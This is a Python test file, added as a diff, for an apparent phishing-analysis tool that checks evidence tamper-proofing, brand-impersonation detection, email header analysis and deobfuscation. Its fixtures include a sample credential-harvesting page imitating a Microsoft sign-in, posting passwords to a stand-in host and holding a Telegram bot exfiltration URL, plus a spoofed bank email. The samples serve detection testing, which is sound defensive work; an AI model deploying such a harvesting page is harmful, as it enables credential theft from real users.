@@ -1,0 +1,166 @@
+"""The tests that matter: the evidence pack has to survive being attacked."""
+
+import json
+import os
+import shutil
+import sys
+import tempfile
+import unittest
+
+sys.path.insert(0, os.path.dirname(os.path.dirname(os.path.abspath(__file__))))
+
+from chainfish import analyze, deobf, extract, ingest, report, verify
+from chainfish.case import Case, sha256_file
+
+KIT = """<html><head><title>Microsoft Sign in</title></head><body>
+<form action="https://collect.example/send.php" method="post">
+  <input type="email" name="email"><input type="password" name="pass">
+</form>
+<script>var t="https://api.telegram.org/bot123456789:AAHdqTcvCH1vGWJxfSeofSAs0K5PALDsaw/sendMessage";</script>
+</body></html>"""
+
+
+class CaseTests(unittest.TestCase):
+    def setUp(self):
+        self.root = tempfile.mkdtemp(prefix="cf-test-")
+        self.case = Case(self.root)
+        self.art = self.case.add_bytes(KIT.encode(), source="memory", method="test", label="page")
+        self.res = analyze.score_and_verdict(analyze.analyse_document(self.case, self.art, KIT))
+
+    def tearDown(self):
+        shutil.rmtree(self.root, ignore_errors=True)
+
+    def _seal(self):
+        payload = {"analysis": self.res.to_dict(), "artefacts": self.case.artefacts}
+        report.write_json(self.root, payload)
+        self.case.append("report", report_sha256=sha256_file(os.path.join(self.root, "report.json")))
+        self.case.seal({})
+
+    def test_artefact_hash_matches_bytes(self):
+        path = os.path.join(self.root, "objects", self.art["sha256"])
+        self.assertEqual(sha256_file(path), self.art["sha256"])
+
+    def test_ledger_chain_links(self):
+        entries = [json.loads(l) for l in open(os.path.join(self.root, "ledger.jsonl")) if l.strip()]
+        self.assertGreaterEqual(len(entries), 1)
+        self.assertEqual(entries[0]["prev"], "0" * 64)
+
+    def test_verify_passes_on_a_fresh_pack(self):
+        self._seal()
+        ok, lines = verify.verify_case(self.root)
+        self.assertTrue(ok, "\n".join(lines))
+
+    def test_verify_catches_an_edited_object(self):
+        self._seal()
+        path = os.path.join(self.root, "objects", self.art["sha256"])
+        with open(path, "r+b") as fh:
+            fh.seek(10)
+            fh.write(b"X")
+        ok, _ = verify.verify_case(self.root)
+        self.assertFalse(ok)
+
+    def test_verify_catches_an_edited_ledger(self):
+        self._seal()
+        path = os.path.join(self.root, "ledger.jsonl")
+        lines = open(path).read().splitlines()
+        lines[0] = lines[0].replace('"action": "capture"', '"action": "captured"')
+        open(path, "w").write("\n".join(lines) + "\n")
+        ok, _ = verify.verify_case(self.root)
+        self.assertFalse(ok)
+
+    def test_verify_catches_an_edited_report(self):
+        self._seal()
+        path = os.path.join(self.root, "report.json")
+        data = json.load(open(path))
+        data["analysis"]["score"] = 0
+        json.dump(data, open(path, "w"))
+        ok, _ = verify.verify_case(self.root)
+        self.assertFalse(ok)
+
+    def test_evidence_excerpt_is_reproducible(self):
+        self._seal()
+        ok, lines = verify.verify_case(self.root)
+        self.assertTrue(any("evidence excerpts re-derived" in l for l in lines))
+
+
+class AnalysisTests(unittest.TestCase):
+    def setUp(self):
+        self.root = tempfile.mkdtemp(prefix="cf-test-")
+        self.case = Case(self.root)
+
+    def tearDown(self):
+        shutil.rmtree(self.root, ignore_errors=True)
+
+    def test_harvest_target_is_found_and_is_cross_origin(self):
+        art = self.case.add_bytes(KIT.encode(), source="memory", method="test", label="page")
+        res = analyze.analyse_document(self.case, art, KIT, page_url="https://login.example/")
+        self.assertEqual(len(res.harvest_targets), 1)
+        self.assertTrue(res.harvest_targets[0].cross_origin)
+        self.assertEqual(res.harvest_targets[0].transport, "telegram")
+
+    def test_telegram_token_is_extracted(self):
+        art = self.case.add_bytes(KIT.encode(), source="memory", method="test", label="page")
+        res = analyze.analyse_document(self.case, art, KIT)
+        self.assertEqual(len(res.indicators["telegram_bot_tokens"]), 1)
+
+    def test_legit_login_page_on_its_own_domain_is_not_an_impersonation(self):
+        page = '<html><head><title>Microsoft account</title></head><body><input type="password" name="p"></body></html>'
+        art = self.case.add_bytes(page.encode(), source="memory", method="test", label="page")
+        res = analyze.analyse_document(self.case, art, page, page_url="https://login.microsoftonline.com/")
+        self.assertEqual(res.page["brands_claimed"], [])
+
+    def test_impersonation_fires_off_domain(self):
+        page = '<html><head><title>Microsoft account</title></head><body><input type="password" name="p"></body></html>'
+        art = self.case.add_bytes(page.encode(), source="memory", method="test", label="page")
+        res = analyze.analyse_document(self.case, art, page, page_url="https://micros0ft-verify.example/")
+        self.assertIn("microsoft", res.page["brands_claimed"])
+
+    def test_no_context_means_no_kit_verdict(self):
+        page = '<html><head><title>Sign in</title></head><body><input type="password" name="p"><script>document.cookie</script></body></html>'
+        art = self.case.add_bytes(page.encode(), source="memory", method="test", label="page")
+        res = analyze.score_and_verdict(analyze.analyse_document(self.case, art, page))
+        self.assertLessEqual(res.score, 25)
+        self.assertIn(res.verdict, ("weak-signal", "no-signal"))
+
+    def test_eml_sender_infrastructure(self):
+        eml = (b"From: Bank <alert@bank-secure.example>\n"
+               b"Return-Path: <bounce@other.example>\n"
+               b"Subject: Verify\nMessage-ID: <1@mail.example>\n"
+               b"Received: from mx.example (mx.example [203.0.113.9]) by inbox.example; Mon, 1 Jan 2026 00:00:00 +0000\n"
+               b"Authentication-Results: inbox.example; spf=fail dkim=none dmarc=fail\n"
+               b"Content-Type: text/html\n\n<html><body><a href='https://collect.example/x'>go</a></body></html>")
+        art = self.case.add_bytes(eml, source="memory", method="test", label="message")
+        res = analyze.analyse_message(self.case, art, eml)
+        self.assertEqual(res.sender["from_domain"], "bank-secure.example")
+        self.assertEqual(res.sender["originating_ip"], "203.0.113.9")
+        codes = {f.code for f in res.findings}
+        self.assertIn("identity-return-path", codes)
+        self.assertIn("auth-dmarc", codes)
+
+
+class ExtractionTests(unittest.TestCase):
+    def test_deobfuscation_layers(self):
+        text = 'var a="\\x68\\x74\\x74\\x70";var b=atob("aHR0cHM6Ly9leGFtcGxlLm9yZy8=");'
+        layers = dict(deobf.layers(text))
+        self.assertIn("https://example.org/", layers["decoded-1"])
+
+    def test_url_classification(self):
+        info = extract.classify("http://203.0.113.5/login.php")
+        self.assertTrue(info["is_ip"])
+        self.assertTrue(info["php_endpoint"])
+
+    def test_defang(self):
+        self.assertEqual(extract.defang("https://evil.example/x"), "hxxps://evil[.]example/x")
+
+    def test_domains_ignore_code_noise(self):
+        found = [d for _, d in extract.domains("window.location.hash.substr(1) and evil-login.top")]
+        self.assertIn("evil-login.top", found)
+        self.assertNotIn("hash.substr", found)
+
+    def test_sniff(self):
+        self.assertEqual(ingest.sniff(b"Received: from x\nFrom: a@b\n\nbody"), "eml")
+        self.assertEqual(ingest.sniff(b"<html><body></body></html>"), "html")
+
+
+if __name__ == "__main__":
+    unittest.main()
